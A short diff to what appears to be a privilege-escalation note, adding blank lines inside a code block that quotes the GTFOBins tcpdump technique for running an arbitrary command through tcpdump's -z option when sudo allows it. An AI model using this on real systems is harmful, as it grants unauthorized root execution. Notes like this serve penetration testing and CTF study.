@@ -7,9 +7,13 @@ sudo -l
 https://gtfobins.github.io/gtfobins/tcpdump/
 
 `COMMAND='id'
+
 TF=$(mktemp)
+
 echo "$COMMAND" > $TF
+
 chmod +x $TF
+
 tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z $TF`
 
 ![image](https://github.com/user-attachments/assets/ee7debed-6084-4f0e-80e5-441ea7ea2d6f)
